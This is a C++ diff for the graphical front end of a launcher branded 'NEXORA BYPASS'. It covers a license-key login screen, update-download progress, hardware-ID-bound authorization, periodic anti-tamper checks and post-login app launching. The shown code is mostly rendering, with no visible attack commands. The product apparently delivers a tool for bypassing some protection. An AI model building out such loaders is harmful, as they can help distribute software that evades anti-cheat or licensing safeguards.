+    path.AddArc(x, y + h - d, d, d, 90.0f, 90.0f);
+    path.CloseFigure();
+}
+
+void FillRoundRect(Graphics& g, float x, float y, float w, float h, float r, const Brush& brush) {
+    GraphicsPath path; AddRoundedRect(path, x, y, w, h, r); g.FillPath(&brush, &path);
+}
+
+void DrawRoundRect(Graphics& g, float x, float y, float w, float h, float r, const Color& col, float width = 1.0f) {
+    GraphicsPath path; AddRoundedRect(path, x, y, w, h, r); Pen pen(col, width); g.DrawPath(&pen, &path);
+}
+
+void DrawGlowText(Graphics& g, const std::wstring& text, const Font& font,
+                  const RectF& rc, const StringFormat& sf, const Color& mainCol, const Color& glowCol) {
+    for (int ox = -1; ox <= 1; ++ox) {
+        for (int oy = -1; oy <= 1; ++oy) {
+            if (ox == 0 && oy == 0) continue;
+            RectF grc(rc.X + (float)ox * 1.1f, rc.Y + (float)oy * 1.1f, rc.Width, rc.Height);
+            SolidBrush gb(Color(24, glowCol.GetR(), glowCol.GetG(), glowCol.GetB()));
+            g.DrawString(text.c_str(), -1, &font, grc, &sf, &gb);
+        }
+    }
+    SolidBrush mb(mainCol);
+    g.DrawString(text.c_str(), -1, &font, rc, &sf, &mb);
+}
+
+std::wstring GetInputString() {
+    std::wstring s; s.reserve(g_inputChars.size());
+    for (const auto& tc : g_inputChars) s.push_back(tc.ch);
+    return s;
+}
+
+void PushChar(wchar_t ch) {
+    if (g_inputChars.size() < 30) g_inputChars.push_back({ ch, 0.0f });
+}
+
+void UpdateScrambleSubtitle(float dt) {
+    g_subElapsed += dt;
+    if (g_subElapsed >= 3.5f) {
+        g_subElapsed = 0.0f;
+        g_subIndex = (g_subIndex + 1) % 3;
+        g_decryptProg = 0.0f;
+    }
+    const std::wstring& target = g_subtitles[g_subIndex];
+    if (g_decryptProg < 1.0f) {
+        g_decryptProg = ClampF(g_decryptProg + dt * 1.4f, 0.0f, 1.0f);
+        static const wchar_t* charset = L"ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789";
+        int lockedCount = (int)(g_decryptProg * (float)target.size());
+        g_displaySub.resize(target.size());
+        for (size_t i = 0; i < target.size(); ++i) {
+            g_displaySub[i] = ((int)i < lockedCount || target[i] == L' ') ? target[i] : charset[rand() % 36];
+        }
+    } else {
+        g_displaySub = target;
+    }
+}
+
+void InitParticles() {
+    g_particles.clear();
+    srand((unsigned int)time(nullptr));
+    const Color palette[3] = {
+        Color(255, 0, 220, 255),
+        Color(255, 14, 135, 255),
+        Color(255, 168, 85, 247)
+    };
+    for (int i = 0; i < 18; ++i) {
+        CyberParticle p;
+        p.x = 26.0f + (float)(rand() % (WIN_W - 52));
+        p.y = 26.0f + (float)(rand() % (WIN_H - 52));
+        p.vx = ((rand() % 100) - 50) / 3.8f;
+        p.vy = -8.0f - (float)(rand() % 14);
+        p.kind = i % 3;
+        p.size = (p.kind == 2) ? (4.0f + (rand() % 3)) : (1.5f + (rand() % 8) / 10.0f);
+        p.phase = (float)(rand() % 628) / 100.0f;
+        p.speed = 1.6f + (rand() % 14) / 10.0f;
+        p.rot = (float)(rand() % 360);
+        p.col = palette[i % 3];
+        g_particles.push_back(p);
+    }
+}
+
+void UpdateParticles(float dt) {
+    for (auto& p : g_particles) {
+        p.x += p.vx * dt;
+        p.y += p.vy * dt;
+        p.phase += p.speed * dt;
+        p.rot += 28.0f * dt;
+        if (p.y < 26.0f) { p.y = (float)WIN_H - 28.0f; p.x = 26.0f + (float)(rand() % (WIN_W - 52)); }
+        if (p.x < 26.0f) p.x = (float)WIN_W - 28.0f;
+        if (p.x > WIN_W - 26.0f) p.x = 26.0f;
+    }
+}
+
+void DrawCyberParticles(Graphics& g) {
+    for (const auto& p : g_particles) {
+        float pulse = 0.65f + 0.35f * sinf(p.phase);
+        if (p.kind == 0) {
+            const float radii[4] = { 14.0f, 10.0f, 6.0f, 3.2f };
+            const int alphas[4]  = { 8, 16, 30, 55 };
+            for (int i = 0; i < 4; ++i) {
+                SolidBrush hb(Color((int)((float)alphas[i] * pulse), p.col.GetR(), p.col.GetG(), p.col.GetB()));
+                g.FillEllipse(&hb, p.x - radii[i], p.y - radii[i], radii[i] * 2.0f, radii[i] * 2.0f);
+            }
+            SolidBrush core(Color((int)(210.0f * pulse), 220, 248, 255));
+            g.FillEllipse(&core, p.x - p.size, p.y - p.size, p.size * 2.0f, p.size * 2.0f);
+        } else if (p.kind == 1) {
+            SolidBrush sp(Color((int)(185.0f * pulse), p.col.GetR(), p.col.GetG(), p.col.GetB()));
+            g.FillEllipse(&sp, p.x - p.size, p.y - p.size, p.size * 2.0f, p.size * 2.0f);
+        } else {
+            PointF hex[6];
+            float rad0 = p.rot * 3.14159f / 180.0f;
+            for (int k = 0; k < 6; ++k) {
+                float a = rad0 + (float)k * 1.0472f;
+                hex[k] = PointF(p.x + cosf(a) * p.size, p.y + sinf(a) * p.size);
+            }
+            Pen hp(Color((int)(110.0f * pulse), p.col.GetR(), p.col.GetG(), p.col.GetB()), 1.1f);
+            g.DrawPolygon(&hp, hex, 6);
+        }
+    }
+}
+
+void DrawUserIcon(Graphics& g, float cx, float cy, const Color& col) {
+    Pen p(col, 1.6f); p.SetStartCap(LineCapRound); p.SetEndCap(LineCapRound);
+    g.DrawEllipse(&p, cx - 3.6f, cy - 7.0f, 7.2f, 7.2f);
+    g.DrawArc(&p, cx - 6.8f, cy + 1.5f, 13.6f, 9.0f, 185.0f, 170.0f);
+}
+
+void DrawKeyIcon(Graphics& g, float cx, float cy, const Color& col) {
+    SolidBrush b(col);
+    GraphicsState st = g.Save();
+    g.TranslateTransform(cx, cy); g.RotateTransform(-45.0f);
+    g.FillEllipse(&b, -7.5f, -4.0f, 8.0f, 8.0f);
+    SolidBrush cut(C_HANDLE_BG());
+    g.FillEllipse(&cut, -5.0f, -1.5f, 3.0f, 3.0f);
+    Pen p(col, 2.4f); p.SetStartCap(LineCapRound); p.SetEndCap(LineCapRound);
+    g.DrawLine(&p, -0.5f, 0.0f, 8.0f, 0.0f);
+    g.DrawLine(&p, 4.5f, 0.0f, 4.5f, 3.5f);
+    g.DrawLine(&p, 7.5f, 0.0f, 7.5f, 3.5f);
+    g.Restore(st);
+}
+
+void DrawDiscordIcon(Graphics& g, float cx, float cy, const Color& col) {
+    SolidBrush b(col);
+    GraphicsPath body;
+    PointF pts[] = {
+        {cx - 9.0f, cy - 6.0f}, {cx - 4.0f, cy - 8.0f}, {cx - 2.5f, cy - 6.0f},
+        {cx + 2.5f, cy - 6.0f}, {cx + 4.0f, cy - 8.0f}, {cx + 9.0f, cy - 6.0f},
+        {cx + 12.0f, cy + 4.0f}, {cx + 6.5f, cy + 8.0f}, {cx + 4.0f, cy + 5.5f},
+        {cx - 4.0f, cy + 5.5f}, {cx - 6.5f, cy + 8.0f}, {cx - 12.0f, cy + 4.0f}
+    };
+    body.AddClosedCurve(pts, 12, 0.35f);
+    g.FillPath(&b, &body);
+    SolidBrush eyes(Color(255, 16, 20, 24));
+    g.FillEllipse(&eyes, cx - 5.5f, cy - 2.0f, 3.6f, 4.0f);
+    g.FillEllipse(&eyes, cx + 1.9f, cy - 2.0f, 3.6f, 4.0f);
+}
+
+void DrawYouTubeIcon(Graphics& g, float cx, float cy, bool hovered) {
+    Color bgCol = hovered ? Color(255, 255, 0, 51) : C_ICON_DIM();
+    FillRoundRect(g, cx - 12.0f, cy - 8.5f, 24.0f, 17.0f, 4.5f, SolidBrush(bgCol));
+    SolidBrush triBrush(hovered ? C_WHITE() : Color(255, 16, 20, 24));
+    PointF tri[3] = { {cx - 2.5f, cy - 4.0f}, {cx + 5.0f, cy}, {cx - 2.5f, cy + 4.0f} };
+    g.FillPolygon(&triBrush, tri, 3);
+}
+
+void DrawTooltip(Graphics& g, float cx, float y, const std::wstring& text, const Color& accentCol) {
+    FontFamily ff(L"Segoe UI");
+    Font fTip(&ff, 8.2f, FontStyleBold, UnitPoint);
+    float w = (float)text.length() * 6.4f + 18.0f;
+    float x = cx - w * 0.5f;
+    if (x + w > WIN_W - 10.0f) x = WIN_W - 10.0f - w;
+
+    FillRoundRect(g, x, y, w, 22.0f, 5.0f, SolidBrush(Color(240, 14, 18, 22)));
+    DrawRoundRect(g, x, y, w, 22.0f, 5.0f, accentCol, 1.0f);
+
+    StringFormat sf; sf.SetAlignment(StringAlignmentCenter); sf.SetLineAlignment(StringAlignmentCenter);
+    SolidBrush tb(C_WHITE());
+    g.DrawString(text.c_str(), -1, &fTip, RectF(x, y, w, 22.0f), &sf, &tb);
+}
+
+void DrawExactSpinner(Graphics& g, float cx, float cy) {
+    Pen arc1(C_SPIN_1(), 3.2f); arc1.SetStartCap(LineCapRound); arc1.SetEndCap(LineCapRound);
+    g.DrawArc(&arc1, cx - 44.0f, cy - 44.0f, 88.0f, 88.0f, g_spinAngle, 255.0f);
+    Pen arc2(C_SPIN_2(), 3.0f); arc2.SetStartCap(LineCapRound); arc2.SetEndCap(LineCapRound);
+    g.DrawArc(&arc2, cx - 35.0f, cy - 35.0f, 70.0f, 70.0f, g_spinAngle * 1.28f + 55.0f, 215.0f);
+    Pen arc3(C_SPIN_3(), 2.8f); arc3.SetStartCap(LineCapRound); arc3.SetEndCap(LineCapRound);
+    g.DrawArc(&arc3, cx - 26.0f, cy - 26.0f, 52.0f, 52.0f, g_spinAngle * 1.62f + 135.0f, 175.0f);
+}
+
+void DrawAnimatedResultMark(Graphics& g, float cx, float cy, bool success, float t) {
+    Color col = success ? C_GREEN_OK() : C_RED_ERR();
+    SolidBrush halo(Color((int)(34.0f * t), col.GetR(), col.GetG(), col.GetB()));
+    g.FillEllipse(&halo, cx - 52.0f, cy - 52.0f, 104.0f, 104.0f);
+
+    float ringT = (t < 0.55f) ? (t / 0.55f) : 1.0f;
+    Pen ringPen(col, 3.4f); ringPen.SetStartCap(LineCapRound); ringPen.SetEndCap(LineCapRound);
+    g.DrawArc(&ringPen, cx - 40.0f, cy - 40.0f, 80.0f, 80.0f, -90.0f, 360.0f * ringT);
+
+    if (t > 0.4f) {
+        float mT = ClampF((t - 0.4f) / 0.6f, 0.0f, 1.0f);
+        Pen markPen(col, 4.4f);
+        markPen.SetStartCap(LineCapRound); markPen.SetEndCap(LineCapRound); markPen.SetLineJoin(LineJoinRound);
+        if (success) {
+            float x0 = cx - 17.0f, y0 = cy + 2.0f, x1 = cx - 5.0f, y1 = cy + 14.0f, x2 = cx + 19.0f, y2 = cy - 13.0f;
+            if (mT < 0.42f) {
+                float s = mT / 0.42f;
+                g.DrawLine(&markPen, x0, y0, Lerp(x0, x1, s), Lerp(y0, y1, s));
+            } else {
+                float s = (mT - 0.42f) / 0.58f;
+                g.DrawLine(&markPen, x0, y0, x1, y1);
+                g.DrawLine(&markPen, x1, y1, Lerp(x1, x2, s), Lerp(y1, y2, s));
+            }
+        } else {
+            float s1 = (mT < 0.5f) ? (mT / 0.5f) : 1.0f;
+            g.DrawLine(&markPen, cx - 13.0f, cy - 13.0f, Lerp(cx - 13.0f, cx + 13.0f, s1), Lerp(cy - 13.0f, cy + 13.0f, s1));
+            if (mT > 0.5f) {
+                float s2 = (mT - 0.5f) / 0.5f;
+                g.DrawLine(&markPen, cx + 13.0f, cy - 13.0f, Lerp(cx + 13.0f, cx - 13.0f, s2), Lerp(cy - 13.0f, cy + 13.0f, s2));
+            }
+        }
+    }
+}
+
+void BeginAuthorization() {
+    SecurityGuard::Enforce();
+    std::wstring key = GetInputString();
+    if (key.empty()) {
+        g_statusText = L"Enter your license key!"; g_statusColor = C_RED_ERR(); g_sliderPos = 0.0f;
+        return;
+    }
+    g_stage = STAGE_AUTH_CHECK; g_stageTime = 0.0f; g_inputFocused = false;
+    CreateThread(nullptr, 0, AuthWorkerThread, new std::string(ToA(key)), 0, nullptr);
+}
+
+// ============================================================================
+// LAYERED FROSTED-GLASS RENDERING (UpdateLayeredWindow)
+// ============================================================================
+void RenderLayeredFrame() {
+    if (!g_hWnd) return;
+
+    HDC screenDC = GetDC(nullptr);
+    HDC memDC = CreateCompatibleDC(screenDC);
+
+    BITMAPINFO bmi{};
+    bmi.bmiHeader.biSize = sizeof(BITMAPINFOHEADER);
+    bmi.bmiHeader.biWidth = WIN_W;
+    bmi.bmiHeader.biHeight = -WIN_H;
+    bmi.bmiHeader.biPlanes = 1;
+    bmi.bmiHeader.biBitCount = 32;
+    bmi.bmiHeader.biCompression = BI_RGB;
+
+    void* pBits = nullptr;
+    HBITMAP hBmp = CreateDIBSection(screenDC, &bmi, DIB_RGB_COLORS, &pBits, nullptr, 0);
+    HBITMAP oldBmp = (HBITMAP)SelectObject(memDC, hBmp);
+
+    Graphics g(memDC);
+    g.Clear(Color(0, 0, 0, 0));
+    g.SetSmoothingMode(SmoothingModeHighQuality);
+    g.SetTextRenderingHint(TextRenderingHintAntiAliasGridFit);
+
+    LinearGradientBrush glassBrush(PointF(0.0f, 0.0f), PointF(0.0f, (float)WIN_H), C_GLASS_TOP(), C_GLASS_BOT());
+    FillRoundRect(g, 1.0f, 1.0f, (float)WIN_W - 2.0f, (float)WIN_H - 2.0f, (float)CORNER_R, glassBrush);
+
+    GraphicsPath winClip;
+    AddRoundedRect(winClip, 2.0f, 2.0f, (float)WIN_W - 4.0f, (float)WIN_H - 4.0f, (float)CORNER_R);
+    g.SetClip(&winClip);
+    DrawCyberParticles(g);
+    g.ResetClip();
+
+    FontFamily ff(L"Segoe UI");
+    StringFormat sfCenter, sfLeft;
+    sfCenter.SetAlignment(StringAlignmentCenter); sfCenter.SetLineAlignment(StringAlignmentCenter);
+    sfLeft.SetAlignment(StringAlignmentNear);     sfLeft.SetLineAlignment(StringAlignmentCenter);
+
+    SolidBrush wBrush(C_WHITE()), cBrush(C_CYAN()), mBrush(C_MUTED());
+
+    Pen closePen(g_hoverClose ? C_WHITE() : C_ICON_DIM(), 2.0f);
+    closePen.SetStartCap(LineCapRound); closePen.SetEndCap(LineCapRound);
+    g.DrawLine(&closePen, 422.0f, 24.0f, 436.0f, 38.0f);
+    g.DrawLine(&closePen, 436.0f, 24.0f, 422.0f, 38.0f);
+
+    if (g_stage == STAGE_VERIFYING || g_stage == STAGE_INSTALLING || g_stage == STAGE_AUTH_CHECK || g_stage == STAGE_OPENING_APP) {
+        DrawExactSpinner(g, WIN_W * 0.5f, 156.0f);
+        Font fLoad(&ff, 12.0f, FontStyleRegular, UnitPoint);
+
+        if (g_stage == STAGE_VERIFYING) {
+            RectF rcTxt(0.0f, 252.0f, (float)WIN_W, 28.0f);
+            DrawGlowText(g, L"Checking for updates...", fLoad, rcTxt, sfCenter,
+                         Color(255, 195, 202, 206), Color(255, 195, 210, 220));
+        } else if (g_stage == STAGE_INSTALLING) {
+            std::wstring upTitle = L"Updating package (v" + ToW(g_cfg.version) + L")";
+            RectF rcTxt(0.0f, 232.0f, (float)WIN_W, 26.0f);
+            DrawGlowText(g, upTitle, fLoad, rcTxt, sfCenter,
+                         Color(255, 225, 235, 242), C_CYAN());
+
+            EnterCriticalSection(&g_cs);
+            float pctF = g_dlPct;
+            int pct = (int)(pctF * 100.0f);
+            double dMB = g_dlDoneMB, tMB = g_dlTotalMB;
+            LeaveCriticalSection(&g_cs);
+
+            float barX = 70.0f, barY = 268.0f, barW = 320.0f, barH = 8.0f;
+            FillRoundRect(g, barX, barY, barW, barH, 4.0f, SolidBrush(C_INPUT_BG()));
+            float fillW = barW * ClampF(pctF, 0.0f, 1.0f);
+            if (fillW > 1.0f) {
+                FillRoundRect(g, barX, barY, fillW, barH, 4.0f, SolidBrush(C_CYAN()));
+            }
+
+            Font fProg(&ff, 10.5f, FontStyleBold, UnitPoint);
+            wchar_t progBuf[64];
+            swprintf(progBuf, 64, L"%d%%   •   %.1f MB / %.1f MB", pct, dMB, tMB);
+            RectF rcProg(0.0f, 286.0f, (float)WIN_W, 26.0f);
+            DrawGlowText(g, progBuf, fProg, rcProg, sfCenter,
+                         Color(255, 185, 196, 204), C_CYAN());
+        } else if (g_stage == STAGE_AUTH_CHECK) {
+            RectF rcTxt(0.0f, 252.0f, (float)WIN_W, 28.0f);
+            DrawGlowText(g, L"Verifying license...", fLoad, rcTxt, sfCenter,
+                         Color(255, 200, 218, 226), C_CYAN());
+        } else {
+            EnterCriticalSection(&g_cs);
+            std::wstring stMsg = g_openingStatus;
+            LeaveCriticalSection(&g_cs);
+
+            RectF rcTxt(20.0f, 250.0f, (float)WIN_W - 40.0f, 32.0f);
+            DrawGlowText(g, stMsg, fLoad, rcTxt, sfCenter,
+                         Color(255, 215, 235, 245), C_CYAN());
+        }
+
+    } else if (g_stage == STAGE_DOWNLOAD_COMPLETE) {
+        DrawAnimatedResultMark(g, WIN_W * 0.5f, 134.0f, true, g_dlDoneAnim);
+
+        Font fTitle(&ff, 14.0f, FontStyleBold, UnitPoint);
+        RectF rcTitle(0.0f, 196.0f, (float)WIN_W, 28.0f);
+        DrawGlowText(g, L"Update Ready!", fTitle, rcTitle, sfCenter, C_GREEN_OK(), C_GREEN_OK());
+
+        EnterCriticalSection(&g_cs);
+        std::wstring verW = ToW(g_cfg.version);
+        double tMB = g_dlTotalMB;
+        bool saved = g_dlFileSaved;
+        LeaveCriticalSection(&g_cs);
+
+        Font fInfo(&ff, 10.0f, FontStyleRegular, UnitPoint);
+        wchar_t infoBuf[128];
+        swprintf(infoBuf, 128, L"Version v%s  •  %.1f MB  •  %s",
+                 verW.empty() ? L"Latest" : verW.c_str(),
+                 tMB,
+                 saved ? L"Verified" : L"Ready");
+        RectF rcInfo(0.0f, 226.0f, (float)WIN_W, 24.0f);
+        g.DrawString(infoBuf, -1, &fInfo, rcInfo, &sfCenter, &mBrush);
+
+        Font fSubHint(&ff, 9.2f, FontStyleRegular, UnitPoint);
+        RectF rcHint(0.0f, 254.0f, (float)WIN_W, 22.0f);
+        g.DrawString(L"Opening Nexora Login Form...", -1, &fSubHint, rcHint, &sfCenter, &cBrush);
+
+        Color btnCol = g_hoverContinueLogin ? Color(255, 18, 205, 240) : C_CYAN();
+        FillRoundRect(g, R_CONTINUE_LOGIN_BTN.x, R_CONTINUE_LOGIN_BTN.y,
+                      R_CONTINUE_LOGIN_BTN.w, R_CONTINUE_LOGIN_BTN.h, 6.0f, SolidBrush(btnCol));
+        Font fBtn(&ff, 11.0f, FontStyleBold, UnitPoint);
+        RectF rcBtn(R_CONTINUE_LOGIN_BTN.x, R_CONTINUE_LOGIN_BTN.y,
+                    R_CONTINUE_LOGIN_BTN.w, R_CONTINUE_LOGIN_BTN.h);
+        g.DrawString(L"Continue to Login", -1, &fBtn, rcBtn, &sfCenter, &wBrush);
+
+    } else if (g_stage == STAGE_AUTH_RESULT) {
+        DrawAnimatedResultMark(g, WIN_W * 0.5f, 162.0f, g_authSuccess, g_resultAnim);
+        Font fRes(&ff, 12.5f, FontStyleBold, UnitPoint);
+        Color resCol = g_authSuccess ? C_GREEN_OK() : C_RED_ERR();
+        RectF rcTxt(0.0f, 248.0f, (float)WIN_W, 30.0f);
+        DrawGlowText(g, g_authResultMsg, fRes, rcTxt, sfCenter, resCol, resCol);
+
+    } else {
+        Font fLogo(&ff, 21.0f, FontStyleBold, UnitPoint);
+        RectF rcLeft(50.0f, 68.0f, 180.0f, 44.0f);
+        RectF rcRight(234.0f, 68.0f, 180.0f, 44.0f);
+        StringFormat sfRight; sfRight.SetAlignment(StringAlignmentFar); sfRight.SetLineAlignment(StringAlignmentCenter);
+
+        g.DrawString(L"NEXORA", -1, &fLogo, rcLeft, &sfRight, &wBrush);
+        g.DrawString(L"BYPASS", -1, &fLogo, rcRight, &sfLeft, &cBrush);
+
+        Font fSub(&ff, 9.2f, FontStyleBold, UnitPoint);
+        RectF rcSub(0.0f, 114.0f, (float)WIN_W, 24.0f);
+        g.DrawString(g_displaySub.c_str(), -1, &fSub, rcSub, &sfCenter, &mBrush);
+
+        FillRoundRect(g, R_INPUT_BOX.x, R_INPUT_BOX.y, R_INPUT_BOX.w, R_INPUT_BOX.h, 6.0f, SolidBrush(C_INPUT_BG()));
+        if (g_focusLineW > 1.0f) {
+            float barX = R_INPUT_BOX.x + (R_INPUT_BOX.w - g_focusLineW) * 0.5f;
+            FillRoundRect(g, barX, R_INPUT_BOX.y + R_INPUT_BOX.h - 2.5f, g_focusLineW, 2.5f, 1.2f, SolidBrush(C_CYAN()));
+        }
+
+        DrawUserIcon(g, R_INPUT_BOX.x + R_INPUT_BOX.w - 24.0f, R_INPUT_BOX.y + 24.0f,
+                     g_inputFocused ? C_CYAN() : C_ICON_DIM());
+
+        if (!g_inputChars.empty()) {
+            Pen clrP(g_hoverClear ? C_WHITE() : C_ICON_DIM(), 1.5f);
+            clrP.SetStartCap(LineCapRound); clrP.SetEndCap(LineCapRound);
+            g.DrawLine(&clrP, 354.0f, 196.0f, 362.0f, 204.0f);
+            g.DrawLine(&clrP, 362.0f, 196.0f, 354.0f, 204.0f);
+        }
+
+        Font fInput(&ff, 10.5f, FontStyleRegular, UnitPoint);
+        float textX = R_INPUT_BOX.x + 16.0f;
+        float textY = R_INPUT_BOX.y + 14.5f;
+
+        if (g_inputChars.empty()) {
+            SolidBrush phBrush(Color(255, 118, 125, 130));
+            g.DrawString(L"Enter License Key", -1, &fInput, PointF(textX, textY), &phBrush);
+        } else {
+            GraphicsPath clipInput;
+            clipInput.AddRectangle(RectF(R_INPUT_BOX.x + 12.0f, R_INPUT_BOX.y, R_INPUT_BOX.w - 72.0f, R_INPUT_BOX.h));
+            g.SetClip(&clipInput);
+            float curX = textX;
+            for (const auto& tc : g_inputChars) {
+                wchar_t s[2] = { tc.ch, 0 };
+                RectF measured;
+                g.MeasureString(s, 1, &fInput, PointF(0.0f, 0.0f), StringFormat::GenericTypographic(), &measured);
+                SolidBrush chBrush(Color((int)(255.0f * tc.alpha), 232, 238, 242));
+                g.DrawString(s, 1, &fInput, PointF(curX, textY), StringFormat::GenericTypographic(), &chBrush);
+                curX += (measured.Width > 1.0f ? measured.Width : 6.0f);
+            }
+            textX = curX;
+            g.ResetClip();
+        }
+
+        if (g_inputFocused && sinf(g_caretBlink) >= 0.0f) {
+            Pen caretPen(C_CYAN(), 1.5f);
+            g.DrawLine(&caretPen, textX + 1.0f, R_INPUT_BOX.y + 15.0f, textX + 1.0f, R_INPUT_BOX.y + 33.0f);
+        }
+
+        FillRoundRect(g, R_SLIDER_TRACK.x - 2.0f, R_SLIDER_TRACK.y - 2.0f,
+                      R_SLIDER_TRACK.w + 4.0f, R_SLIDER_TRACK.h + 4.0f, 8.0f,
+                      SolidBrush(Color(35, 3, 185, 221)));
+        FillRoundRect(g, R_SLIDER_TRACK.x, R_SLIDER_TRACK.y, R_SLIDER_TRACK.w, R_SLIDER_TRACK.h, 6.0f, SolidBrush(C_CYAN()));
+
+        Font fBtn(&ff, 11.5f, FontStyleBold, UnitPoint);
+        RectF rcBtn(R_SLIDER_TRACK.x + 26.0f, R_SLIDER_TRACK.y, R_SLIDER_TRACK.w - 26.0f, R_SLIDER_TRACK.h);
+        g.DrawString(L"Swipe to Authorize", -1, &fBtn, rcBtn, &sfCenter, &wBrush);
+
+        float maxTravel = R_SLIDER_TRACK.w - HANDLE_W - (HANDLE_PAD * 2.0f);
+        float hx = R_SLIDER_TRACK.x + HANDLE_PAD + g_sliderPos * maxTravel;
+        float hy = R_SLIDER_TRACK.y + HANDLE_PAD;
+        FillRoundRect(g, hx, hy, HANDLE_W, HANDLE_H, 5.0f, SolidBrush(C_HANDLE_BG()));
+        DrawKeyIcon(g, hx + HANDLE_W * 0.5f, hy + HANDLE_H * 0.5f, C_WHITE());
+
+        Font fStat(&ff, 9.8f, FontStyleBold, UnitPoint);
+        SolidBrush statLblBrush(Color(255, 155, 162, 168));
+        g.DrawString(L"Status :", -1, &fStat, PointF(18.0f, 374.0f), &statLblBrush);
+        RectF rcStat(80.0f, 372.0f, 260.0f, 24.0f);
+        DrawGlowText(g, g_statusText, fStat, rcStat, sfLeft, g_statusColor, g_statusColor);
+
+        DrawYouTubeIcon(g, 382.0f, 382.0f, g_hoverYouTube);
+        DrawDiscordIcon(g, 422.0f, 382.0f, g_hoverDiscord ? Color(255, 88, 101, 242) : C_ICON_DIM());
+
+        if (g_hoverYouTube) {
+            DrawTooltip(g, 382.0f, 338.0f, L"Subscribe Now", Color(255, 255, 0, 51));
+        } else if (g_hoverDiscord) {
+            DrawTooltip(g, 412.0f, 338.0f, L"Join Community", Color(255, 88, 101, 242));
+        }
+    }
+
+    DrawRoundRect(g, 2.0f, 2.0f, (float)WIN_W - 4.0f, (float)WIN_H - 4.0f, (float)CORNER_R, Color(90, 0, 0, 0), 3.0f);
+    DrawRoundRect(g, 1.0f, 1.0f, (float)WIN_W - 2.0f, (float)WIN_H - 2.0f, (float)CORNER_R, Color(95, 3, 185, 221), 1.3f);
+
+    SIZE sz{ WIN_W, WIN_H };
+    POINT ptSrc{ 0, 0 };
+    BLENDFUNCTION bf{ AC_SRC_OVER, 0, 255, AC_SRC_ALPHA };
+    UpdateLayeredWindow(g_hWnd, screenDC, nullptr, &sz, memDC, &ptSrc, 0, &bf, ULW_ALPHA);
+
+    SelectObject(memDC, oldBmp);
+    DeleteObject(hBmp);
+    DeleteDC(memDC);
+    ReleaseDC(nullptr, screenDC);
+}
+
+// ============================================================================
+// WINDOW PROCEDURE
+// ============================================================================
+LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
+    switch (msg) {
+        case WM_CREATE:
+            g_lastTick = GetTickCount64();
+            InitParticles();
+            EnableFrostedBlur(hwnd);
+            SetTimer(hwnd, TIMER_FRAME, 16, nullptr);
+            CreateThread(nullptr, 0, StartupWorkerThread, nullptr, 0, nullptr);
+            return 0;
+
+        case WM_APP_STARTUP_DONE:
+            g_stageTime = 0.0f;
+            if (wParam == 1) {
+                g_stage = STAGE_INSTALLING;
+            } else if (wParam == 2) {
+                g_stage = STAGE_DOWNLOAD_COMPLETE;
+                g_dlDoneAnim = 0.0f;
+                g_statusText = L"Updated";
+                g_statusColor = C_GREEN_OK();
+            } else {
+                g_stage = STAGE_LOGIN;
+            }
+            RenderLayeredFrame();
+            return 0;
+
+        case WM_APP_AUTH_DONE:
+            g_stage = STAGE_AUTH_RESULT;
+            g_stageTime = 0.0f;
+            g_resultAnim = 0.0f;
+            return 0;
+
+        case WM_APP_LAUNCH_STATUS:
+            if (wParam == 1) {
+                PostQuitMessage(0);
+            } else {
+                g_stage = STAGE_LOGIN;
+                g_sliderPos = 0.0f;
+                g_statusText = L"Launch Failed";
+                g_statusColor = C_RED_ERR();
+                RenderLayeredFrame();
+            }
+            return 0;
+
+        case WM_TIMER: {
+            if (wParam == TIMER_FRAME) {
+                ULONGLONG now = GetTickCount64();
+                float dt = (float)(now - g_lastTick) / 1000.0f;
+                g_lastTick = now;
+                if (dt > 0.05f) dt = 0.05f;
+                if (dt < 0.001f) dt = 0.016f;
+
+                g_secCheckTimer += dt;
+                if (g_secCheckTimer >= 2.0f) {
+                    g_secCheckTimer = 0.0f;
+                    SecurityGuard::Enforce();
+                }
+
+                UpdateParticles(dt);
+                g_spinAngle += dt * 310.0f;
+                if (g_spinAngle >= 3600.0f) g_spinAngle -= 3600.0f;
+
+                g_stageTime += dt;
+                g_caretBlink += dt * 5.8f;
+
+                if (g_stage == STAGE_LOGIN) UpdateScrambleSubtitle(dt);
+
+                if (g_stage == STAGE_DOWNLOAD_COMPLETE) {
+                    g_dlDoneAnim = ClampF(g_dlDoneAnim + dt * 2.0f, 0.0f, 1.0f);
+                    if (g_stageTime >= 2.2f) {
+                        g_stage = STAGE_LOGIN;
+                        g_stageTime = 0.0f;
+                    }
+                }
+
+                for (auto& tc : g_inputChars) {
+                    if (tc.alpha < 1.0f) tc.alpha = ClampF(tc.alpha + dt * 9.5f, 0.0f, 1.0f);
+                }
+
+                float targetLine = g_inputFocused ? 150.0f : 0.0f;
+                g_focusLineW = Lerp(g_focusLineW, targetLine, ClampF(dt * 14.0f, 0.0f, 1.0f));
+
+                if (g_stage == STAGE_AUTH_RESULT) {
+                    g_resultAnim = ClampF(g_resultAnim + dt * 1.9f, 0.0f, 1.0f);
+                    if (g_stageTime >= 1.3f) {
+                        if (g_authSuccess && g_sessionToken == ComputeSessionHash(ToA(GetInputString()), g_clientHWID)) {
+                            g_stage = STAGE_OPENING_APP;
+                            g_stageTime = 0.0f;
+                            CreateThread(nullptr, 0, PostLoginLaunchWorkerThread, nullptr, 0, nullptr);
+                        } else {
+                            g_stage = STAGE_LOGIN;
+                            g_sliderPos = 0.0f;
+                            g_statusText = g_authResultMsg;
+                            g_statusColor = C_RED_ERR();
+                        }
+                    }
+                } else if (g_stage == STAGE_LOGIN && !g_isDraggingSlider && g_sliderPos > 0.0f) {
+                    g_sliderPos = ClampF(g_sliderPos - dt * 4.5f, 0.0f, 1.0f);
+                }
+
+                RenderLayeredFrame();
+            }
+            return 0;
+        }
+
+        case WM_CHAR: {
+            if (g_stage != STAGE_LOGIN || !g_inputFocused) return 0;
+            wchar_t ch = (wchar_t)wParam;
+            if (ch == 8) { if (!g_inputChars.empty()) g_inputChars.pop_back(); }
+            else if (ch == 13) BeginAuthorization();
+            else if (ch >= 32) PushChar(ch);
+            RenderLayeredFrame();
+            return 0;
+        }
+
+        case WM_KEYDOWN: {
+            if (g_stage == STAGE_LOGIN && g_inputFocused && (GetKeyState(VK_CONTROL) & 0x8000)) {
+                if (wParam == 'V' && OpenClipboard(hwnd)) {
+                    HANDLE hData = GetClipboardData(CF_UNICODETEXT);
+                    if (hData) {
+                        wchar_t* psz = (wchar_t*)GlobalLock(hData);
+                        if (psz) {
+                            for (int i = 0; psz[i] != 0; ++i) if (psz[i] >= 32) PushChar(psz[i]);
+                            GlobalUnlock(hData);
+                        }
+                    }
